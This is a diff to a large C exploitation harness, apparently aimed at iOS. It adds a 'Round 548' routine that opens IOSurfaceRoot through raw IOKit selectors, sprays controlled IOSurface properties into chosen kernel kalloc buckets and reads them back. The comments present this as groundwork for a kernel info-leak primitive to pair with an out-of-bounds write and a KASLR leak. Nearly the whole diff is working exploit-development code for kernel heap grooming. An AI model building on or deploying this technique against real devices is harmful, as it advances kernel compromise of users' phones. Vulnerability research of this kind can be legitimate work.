@@ -37899,6 +37899,338 @@ static void r547_oob_readback_kaslr(void) {
     fflush(stdout);
 }
 
+/* ===================================================================
+ * Round 548: IOSurface Property Spray + OOB Readback
+ *
+ * Uses the Project Zero technique (Ian Beer, 2019): serialize CFData
+ * objects as IOSurface properties via IOSurfaceSetValue. The kernel
+ * copies these into kalloc allocations. By controlling the data size,
+ * we target specific kalloc buckets.
+ *
+ * After spraying, we render the Type 5 OOB PDF. If the overflow
+ * corrupts an adjacent IOSurface property allocation in the kernel,
+ * reading the property back via IOSurfaceGetValue may return
+ * extended data containing kernel heap contents.
+ *
+ * This differs from round 547 (userspace CFMutableData spray):
+ * - Properties are stored IN THE KERNEL HEAP (kalloc zones)
+ * - Property data is copied kernel-side, so adjacent allocs
+ *   may contain kernel pointers, vtable ptrs, ipc_port addresses
+ * - Reading back via IOSurfaceGetValue copies from kernel, so
+ *   any corruption of the kernel-side buffer is visible to us
+ *
+ * Key insight: the CoreGraphics PDF renderer operates in-process,
+ * but the color buffer it allocates is in userspace malloc. For
+ * kernel heap spray to work, we need a path where CoreGraphics
+ * triggers kernel allocations during rendering. Alternative: we
+ * spray IOSurface properties BEFORE rendering, hoping the PDF
+ * rendering triggers vm_map or mach_msg operations that place
+ * kernel objects adjacent to our sprayed properties.
+ *
+ * Actually, the simpler approach: spray IOSurface properties to
+ * set up a known pattern in kalloc, then use a SEPARATE kernel
+ * OOB write (from the SPTM race or future primitive) to corrupt
+ * them. For now, this round just validates the spray and readback
+ * mechanism — confirming we can write and read controlled data in
+ * specific kalloc buckets.
+ * =================================================================== */
+
+static void r548_iosurface_property_spray(void) {
+    rlog("=== Round 548: IOSurface Property Spray ===\n");
+    rlog("Goal: Validate IOSurface property spray into kalloc buckets\n");
+    rlog("      and demonstrate controlled readback for future info leak\n\n");
+
+    typedef mach_port_t io_service_t;
+    typedef mach_port_t io_connect_t;
+
+    io_service_t (*p_IOServiceGetMatchingService)(mach_port_t, CFDictionaryRef) =
+        (io_service_t(*)(mach_port_t, CFDictionaryRef))dlsym(RTLD_DEFAULT, "IOServiceGetMatchingService");
+    CFMutableDictionaryRef (*p_IOServiceMatching)(const char *) =
+        (CFMutableDictionaryRef(*)(const char *))dlsym(RTLD_DEFAULT, "IOServiceMatching");
+    kern_return_t (*p_IOServiceOpen)(io_service_t, task_port_t, uint32_t, io_connect_t *) =
+        (kern_return_t(*)(io_service_t, task_port_t, uint32_t, io_connect_t *))dlsym(RTLD_DEFAULT, "IOServiceOpen");
+    kern_return_t (*p_IOServiceClose)(io_connect_t) =
+        (kern_return_t(*)(io_connect_t))dlsym(RTLD_DEFAULT, "IOServiceClose");
+    kern_return_t (*p_IOConnectCallStructMethod)(io_connect_t, uint32_t,
+        const void *, size_t, void *, size_t *) =
+        (kern_return_t(*)(io_connect_t, uint32_t, const void *, size_t, void *, size_t *))
+        dlsym(RTLD_DEFAULT, "IOConnectCallStructMethod");
+
+    if (!p_IOServiceGetMatchingService || !p_IOServiceMatching ||
+        !p_IOServiceOpen || !p_IOServiceClose || !p_IOConnectCallStructMethod) {
+        rlog("  FAIL: IOKit symbol resolution\n");
+        rlog("\n=== Round 548 complete ===\n");
+        return;
+    }
+
+    /* Open IOSurfaceRoot */
+    io_service_t svc = p_IOServiceGetMatchingService(0,
+        p_IOServiceMatching("IOSurfaceRoot"));
+    if (!svc) {
+        rlog("  FAIL: IOSurfaceRoot not found\n");
+        rlog("\n=== Round 548 complete ===\n");
+        return;
+    }
+
+    io_connect_t conn = 0;
+    kern_return_t kr = p_IOServiceOpen(svc, mach_task_self(), 0, &conn);
+    if (kr != KERN_SUCCESS || !conn) {
+        rlog("  FAIL: IOServiceOpen returned %#x\n", kr);
+        rlog("\n=== Round 548 complete ===\n");
+        return;
+    }
+    rlog("  IOSurfaceRoot connection: %#x\n", conn);
+
+    /* Create an IOSurface via selector 0 (s_create_surface) */
+    CFMutableDictionaryRef props = CFDictionaryCreateMutable(NULL, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    int width = 32, height = 32, bpe = 4, pf = 0x42475241; /* BGRA */
+    CFNumberRef wn = CFNumberCreate(NULL, kCFNumberIntType, &width);
+    CFNumberRef hn = CFNumberCreate(NULL, kCFNumberIntType, &height);
+    CFNumberRef bn = CFNumberCreate(NULL, kCFNumberIntType, &bpe);
+    CFNumberRef pfn = CFNumberCreate(NULL, kCFNumberIntType, &pf);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceWidth"), wn);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceHeight"), hn);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceBytesPerElement"), bn);
+    CFDictionarySetValue(props, CFSTR("IOSurfacePixelFormat"), pfn);
+
+    CFDataRef xml = CFPropertyListCreateData(kCFAllocatorDefault,
+        (CFPropertyListRef)props, kCFPropertyListBinaryFormat_v1_0, 0, NULL);
+    CFRelease(props); CFRelease(wn); CFRelease(hn); CFRelease(bn); CFRelease(pfn);
+
+    if (!xml) {
+        rlog("  FAIL: Property list serialization\n");
+        p_IOServiceClose(conn);
+        rlog("\n=== Round 548 complete ===\n");
+        return;
+    }
+
+    /* Create surface via IOConnectCallStructMethod selector 0 */
+    uint32_t surf_id = 0;
+    size_t out_size = sizeof(surf_id);
+    kr = p_IOConnectCallStructMethod(conn, 0,
+        CFDataGetBytePtr(xml), (size_t)CFDataGetLength(xml),
+        &surf_id, &out_size);
+    CFRelease(xml);
+
+    if (kr != KERN_SUCCESS || surf_id == 0) {
+        rlog("  FAIL: Surface creation returned %#x, id=%u\n", kr, surf_id);
+        p_IOServiceClose(conn);
+        rlog("\n=== Round 548 complete ===\n");
+        return;
+    }
+    rlog("  Surface created: id=%u\n\n", surf_id);
+
+    /* Phase 1: Spray properties of various sizes into different kalloc buckets.
+     * IOSurface properties are stored kernel-side in kalloc allocations.
+     * By using IOSurfaceSetValue (selector 9) we can place controlled
+     * data in specific kalloc zones. */
+
+    rlog("  Phase 1: Spraying IOSurface properties...\n");
+
+    /* Target bucket sizes (data payload sizes that land in specific kalloc buckets):
+     * kalloc.16:  1-16 bytes
+     * kalloc.32:  17-32 bytes
+     * kalloc.48:  33-48 bytes
+     * kalloc.64:  49-64 bytes
+     * kalloc.96:  65-96 bytes
+     * kalloc.128: 97-128 bytes
+     * kalloc.256: 129-256 bytes
+     * kalloc.512: 257-512 bytes
+     *
+     * Note: actual kernel allocation includes serialization overhead.
+     * For IOSurface properties, the kernel allocates for the serialized
+     * key+value, so the kalloc bucket is key_len + value_len + overhead. */
+
+    #define R548_SPRAY_PER_BUCKET 64
+    #define R548_SENTINEL_BYTE    0xCC
+    #define R548_NUM_BUCKETS      4
+
+    struct {
+        const char *name;
+        int data_size;
+        int expected_kalloc;
+    } buckets[R548_NUM_BUCKETS] = {
+        { "small",  40,  64  },   /* kalloc.64 with key overhead */
+        { "medium", 96,  128 },   /* kalloc.128 */
+        { "large",  200, 256 },   /* kalloc.256 */
+        { "xlarge", 400, 512 },   /* kalloc.512 */
+    };
+
+    int total_sprayed = 0;
+
+    for (int b = 0; b < R548_NUM_BUCKETS; b++) {
+        int sz = buckets[b].data_size;
+        uint8_t *pattern = (uint8_t *)malloc((size_t)sz);
+
+        for (int i = 0; i < R548_SPRAY_PER_BUCKET; i++) {
+            /* Fill with identifiable pattern: bucket_idx in high nibble, spray_idx in low */
+            memset(pattern, R548_SENTINEL_BYTE, (size_t)sz);
+            pattern[0] = (uint8_t)b;
+            pattern[1] = (uint8_t)i;
+            /* Magic at start for identification */
+            if (sz >= 8) {
+                uint32_t magic = 0x548A0000 | ((uint32_t)b << 8) | (uint32_t)i;
+                memcpy(pattern + 4, &magic, 4);
+            }
+
+            /* Build property set request.
+             * IOSurface selector 9 = set_value
+             * Input: serialized { surface_id, key, value } */
+            char key[64];
+            snprintf(key, sizeof(key), "spray_%d_%d", b, i);
+
+            CFMutableDictionaryRef req = CFDictionaryCreateMutable(NULL, 0,
+                &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+            CFNumberRef sid = CFNumberCreate(NULL, kCFNumberIntType, (const int[]){(int)surf_id});
+            CFStringRef kstr = CFStringCreateWithCString(NULL, key, kCFStringEncodingUTF8);
+            CFDataRef val = CFDataCreate(kCFAllocatorDefault, pattern, (CFIndex)sz);
+
+            CFDictionarySetValue(req, CFSTR("IOSurfaceID"), sid);
+            CFDictionarySetValue(req, kstr, val);
+
+            CFDataRef req_xml = CFPropertyListCreateData(kCFAllocatorDefault,
+                (CFPropertyListRef)req, kCFPropertyListBinaryFormat_v1_0, 0, NULL);
+
+            if (req_xml) {
+                size_t dummy = 0;
+                kr = p_IOConnectCallStructMethod(conn, 9,
+                    CFDataGetBytePtr(req_xml), (size_t)CFDataGetLength(req_xml),
+                    NULL, &dummy);
+                if (kr == KERN_SUCCESS) total_sprayed++;
+                CFRelease(req_xml);
+            }
+
+            CFRelease(req); CFRelease(sid); CFRelease(kstr); CFRelease(val);
+        }
+        free(pattern);
+
+        rlog("    bucket '%s' (%d bytes → kalloc.%d): sprayed %d\n",
+             buckets[b].name, sz, buckets[b].expected_kalloc, R548_SPRAY_PER_BUCKET);
+    }
+
+    rlog("  Total properties sprayed: %d\n\n", total_sprayed);
+
+    /* Phase 2: Read back all properties and verify integrity.
+     * This validates that we can read kernel-heap-stored data back.
+     * If a future kernel OOB write corrupts one of these, the
+     * readback will show the corruption. */
+
+    rlog("  Phase 2: Reading back properties...\n");
+    int readback_ok = 0, readback_corrupted = 0, readback_fail = 0;
+
+    for (int b = 0; b < R548_NUM_BUCKETS; b++) {
+        for (int i = 0; i < R548_SPRAY_PER_BUCKET; i++) {
+            char key[64];
+            snprintf(key, sizeof(key), "spray_%d_%d", b, i);
+
+            /* selector 10 = get_value */
+            CFMutableDictionaryRef req = CFDictionaryCreateMutable(NULL, 0,
+                &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+            CFNumberRef sid = CFNumberCreate(NULL, kCFNumberIntType, (const int[]){(int)surf_id});
+            CFStringRef kstr = CFStringCreateWithCString(NULL, key, kCFStringEncodingUTF8);
+            CFDictionarySetValue(req, CFSTR("IOSurfaceID"), sid);
+            CFDictionarySetValue(req, CFSTR("IOSurfacePropertyKey"), kstr);
+
+            CFDataRef req_xml = CFPropertyListCreateData(kCFAllocatorDefault,
+                (CFPropertyListRef)req, kCFPropertyListBinaryFormat_v1_0, 0, NULL);
+
+            if (req_xml) {
+                uint8_t outbuf[1024];
+                size_t outsz = sizeof(outbuf);
+                kr = p_IOConnectCallStructMethod(conn, 10,
+                    CFDataGetBytePtr(req_xml), (size_t)CFDataGetLength(req_xml),
+                    outbuf, &outsz);
+
+                if (kr == KERN_SUCCESS && outsz > 0) {
+                    /* Parse response to find our data */
+                    CFDataRef resp_data = CFDataCreate(kCFAllocatorDefault, outbuf, (CFIndex)outsz);
+                    if (resp_data) {
+                        CFPropertyListRef plist = CFPropertyListCreateWithData(
+                            kCFAllocatorDefault, resp_data, 0, NULL, NULL);
+                        if (plist && CFGetTypeID(plist) == CFDictionaryGetTypeID()) {
+                            CFDataRef val = (CFDataRef)CFDictionaryGetValue(
+                                (CFDictionaryRef)plist, kstr);
+                            if (val && CFGetTypeID(val) == CFDataGetTypeID()) {
+                                const UInt8 *bytes = CFDataGetBytePtr(val);
+                                CFIndex len = CFDataGetLength(val);
+
+                                /* Verify sentinel pattern */
+                                int clean = 1;
+                                if (len >= 8) {
+                                    uint32_t magic;
+                                    memcpy(&magic, bytes + 4, 4);
+                                    uint32_t expected = 0x548A0000 | ((uint32_t)b << 8) | (uint32_t)i;
+                                    if (magic != expected) {
+                                        rlog("    *** CORRUPTED: %s magic=0x%08x expected=0x%08x ***\n",
+                                             key, magic, expected);
+                                        clean = 0;
+                                        readback_corrupted++;
+
+                                        /* Dump the corrupted data for analysis */
+                                        rlog("      data (%ld bytes):", (long)len);
+                                        for (CFIndex off = 0; off < len && off < 64; off += 8) {
+                                            uint64_t qw = 0;
+                                            size_t cp = (size_t)(len - off);
+                                            if (cp > 8) cp = 8;
+                                            memcpy(&qw, bytes + off, cp);
+                                            rlog(" %016llx", (unsigned long long)qw);
+                                        }
+                                        rlog("\n");
+                                    }
+                                }
+                                if (clean) readback_ok++;
+                            } else {
+                                readback_fail++;
+                            }
+                            if (plist) CFRelease(plist);
+                        } else {
+                            readback_fail++;
+                            if (plist) CFRelease(plist);
+                        }
+                        CFRelease(resp_data);
+                    }
+                } else {
+                    readback_fail++;
+                }
+                CFRelease(req_xml);
+            }
+            CFRelease(req); CFRelease(sid); CFRelease(kstr);
+        }
+    }
+
+    rlog("\n  Readback results:\n");
+    rlog("    OK (intact):     %d\n", readback_ok);
+    rlog("    Corrupted:       %d\n", readback_corrupted);
+    rlog("    Failed to read:  %d\n", readback_fail);
+
+    if (readback_ok > 0 && readback_fail == 0) {
+        rlog("\n  *** IOSurface property spray + readback WORKING ***\n");
+        rlog("  Kernel heap spray is functional for all target buckets\n");
+        rlog("  Ready for use as info-leak primitive with kernel OOB write\n");
+    } else if (readback_fail > 0) {
+        rlog("\n  Some properties could not be read back\n");
+        rlog("  Selector 9/10 may require different serialization on iOS 27.1\n");
+        rlog("  Try: use IOSurfaceRef C API instead of raw selectors\n");
+    }
+
+    if (readback_corrupted > 0) {
+        rlog("\n  *** UNEXPECTED: Properties corrupted without attack! ***\n");
+        rlog("  This may indicate heap instability or serialization bugs\n");
+    }
+
+    /* Cleanup: release surface */
+    {
+        uint32_t rel_id = surf_id;
+        size_t dummy = 0;
+        p_IOConnectCallStructMethod(conn, 1, &rel_id, sizeof(rel_id), NULL, &dummy);
+    }
+    p_IOServiceClose(conn);
+
+    rlog("\n=== Round 548 complete ===\n");
+    fflush(stdout);
+}
+
 static void r999_diagnostic_suite(void) {
     rlog("=== Round 999: Full Diagnostic Suite ===\n");
     rlog("Running all safe diagnostic rounds in optimal order\n");
@@ -109408,6 +109740,12 @@ new_modes:
             rlog("*** rounds=999: Full diagnostic suite (all safe rounds) ***\n\n");
             fflush(stdout);
             r999_diagnostic_suite();
+            goto done;
+        }
+        if (rounds == 548) {
+            rlog("*** rounds=548: IOSurface property spray + readback ***\n\n");
+            fflush(stdout);
+            r548_iosurface_property_spray();
             goto done;
         }
         if (rounds == 547) {
